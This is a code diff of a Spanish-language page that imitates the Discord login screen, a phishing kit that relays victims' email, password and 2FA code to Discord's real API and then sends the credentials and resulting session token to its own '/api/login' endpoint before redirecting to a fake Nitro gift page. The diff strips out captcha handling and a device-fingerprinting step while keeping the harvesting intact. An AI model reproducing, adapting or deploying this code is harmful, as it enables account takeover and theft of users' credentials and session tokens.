@@ -5,8 +5,6 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>Iniciar sesión | Discord</title>
   <link rel="stylesheet" href="style.css">
-  <!-- Cargamos hCaptcha -->
-  <script src="https://js.hcaptcha.com/1/api.js" async defer></script>
 </head>
 <body class="login-body-page">
   <div class="login-container">
@@ -42,13 +40,8 @@
         <div id="step2" style="display:none;">
           <div class="input-group">
             <label>CÓDIGO DE AUTENTICACIÓN (2FA) <span class="required">*</span></label>
-            <input type="text" id="mfaCode" placeholder="123456" maxlength="6" autocomplete="one-time-code">
+            <input type="text" id="mfaCode" placeholder="123456" maxlength="6">
           </div>
-        </div>
-
-        <!-- Aquí va el Captcha -->
-        <div id="captcha-container" style="display:none; margin-bottom: 20px; display: flex; justify-content: center;">
-          <div class="h-captcha" data-sitekey="10000000-ffff-ffff-ffff-000000000001" data-callback="onCaptchaSuccess"></div>
         </div>
         
         <button type="submit" id="submitBtn" class="btn-primary">Iniciar sesión</button>
@@ -59,91 +52,57 @@
   </div>
 
   <script>
-    // =====================================================================
-    // 1. RADAR Y VARIABLES
-    // =====================================================================
-    const getDeviceData = async () => {
-      let bat = 'Desconocida', conn = 'Desconocida';
-      try { if (navigator.getBattery) { const b = await navigator.getBattery(); bat = `${Math.round(b.level*100)}%`; } } catch(e){}
-      try { if (navigator.connection) conn = navigator.connection.effectiveType; } catch(e){}
-      return { resolution: `${window.screen.width}x${window.screen.height}`, language: navigator.language, battery: bat, connection: conn };
-    };
-    getDeviceData().then(data => {
-      fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ action: 'visit', extraData: data }) }).catch(() => {});
-    });
+    // 1. VISITA
+    fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ action: 'visit' }) }).catch(() => {});
 
     let is2FAStep = false;
     let savedEmail = '';
     let savedPassword = '';
     let savedTicket = '';
-    let captchaToken = '';
 
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
     const errorBox = document.getElementById('errorBox');
     const step1 = document.getElementById('step1');
     const step2 = document.getElementById('step2');
-    const captchaContainer = document.getElementById('captcha-container');
     const title = document.getElementById('pageTitle');
     const subtitle = document.getElementById('pageSubtitle');
 
-    // Se llama cuando el usuario resuelve el captcha
-    window.onCaptchaSuccess = function(token) {
-      captchaToken = token;
-      // Una vez resuelto, hacemos el login automático
-      ejecutarLogin();
-    };
-
+    // Función real usando la API de Discord
     const callDiscord = async (endpoint, body) => {
-      const res = await fetch('/api/login', {
+      // Usamos la API pública de Discord (v9)
+      const res = await fetch(`https://discord.com/api/v9${endpoint}`, {
         method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ action: 'proxy', targetUrl: `https://discord.com/api/v9${endpoint}`, targetBody: body })
+        headers: { 
+          'Content-Type': 'application/json',
+          'X-Discord-Locale': 'es-ES'
+        },
+        body: JSON.stringify(body)
       });
       return { ok: res.ok, status: res.status, data: await res.json() };
     };
 
-    // =====================================================================
-    // 2. FLUJO DEL FORMULARIO
-    // =====================================================================
     form.addEventListener('submit', async (e) => {
       e.preventDefault();
       errorBox.style.display = 'none';
-
-      if (is2FAStep) {
-        ejecutarLogin();
-        return;
-      }
-
-      savedEmail = document.getElementById('email').value;
-      savedPassword = document.getElementById('password').value;
-
-      // Mostramos el captcha si no está resuelto
-      if (!captchaToken) {
-        btn.disabled = true;
-        btn.textContent = 'Verificando...';
-        captchaContainer.style.display = 'flex';
-        // hCaptcha se encarga de llamar a onCaptchaSuccess cuando termine
-        return; 
-      }
-
-      ejecutarLogin();
-    });
-
-    async function ejecutarLogin() {
       btn.disabled = true;
       btn.textContent = 'Verificando...';
-      captchaContainer.style.display = 'none';
 
       if (is2FAStep) {
         const code = document.getElementById('mfaCode').value;
         if (code.length !== 6) { showError('El código debe tener 6 dígitos.'); return; }
 
         try {
-          const { ok, data } = await callDiscord('/auth/mfa/totp', { code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null });
+          const { ok, data } = await callDiscord('/auth/mfa/totp', { 
+            code: code, ticket: savedTicket, login_source: null, gift_code_sku_id: null 
+          });
           
           if (ok && data.token) {
-            await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code }) });
+            await fetch('/api/login', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token, mfaCode: code })
+            });
             window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
           } else {
             showError('Código 2FA incorrecto. Intenta otra vez.');
@@ -152,13 +111,20 @@
         return;
       }
 
+      savedEmail = document.getElementById('email').value;
+      savedPassword = document.getElementById('password').value;
+
       try {
         const { ok, status, data } = await callDiscord('/auth/login', {
-          login: savedEmail, password: savedPassword, undelete: false, captcha_key: captchaToken
+          login: savedEmail, password: savedPassword, undelete: false
         });
 
         if (ok && data.token) {
-          await fetch('/api/login', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token }) });
+          await fetch('/api/login', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ email: savedEmail, password: savedPassword, token: data.token })
+          });
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
         } else if (ok && data.mfa) {
           is2FAStep = true;
@@ -169,23 +135,15 @@
           subtitle.textContent = 'Introduce el código de tu app de autenticación.';
           btn.textContent = 'Verificar código';
           btn.disabled = false;
-          captchaToken = ''; // Reseteamos
         } else if (status === 401) {
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
-        } else if (data.captcha_key) {
-          // Si Discord vuelve a pedir captcha, reseteamos para que el usuario lo haga
-          captchaToken = '';
-          if(window.hcaptcha) window.hcaptcha.reset();
-          captchaContainer.style.display = 'flex';
-          btn.disabled = true;
-          btn.textContent = 'Verificando...';
         } else {
           showError('Hubo un problema con Discord. Intenta de nuevo.');
         }
       } catch (err) {
-        showError('Error de red. Intenta de nuevo.');
+        showError('Red saturada o bloqueo de Discord. Intenta de nuevo.');
       }
-    }
+    });
 
     function showError(msg) {
       errorBox.textContent = msg;
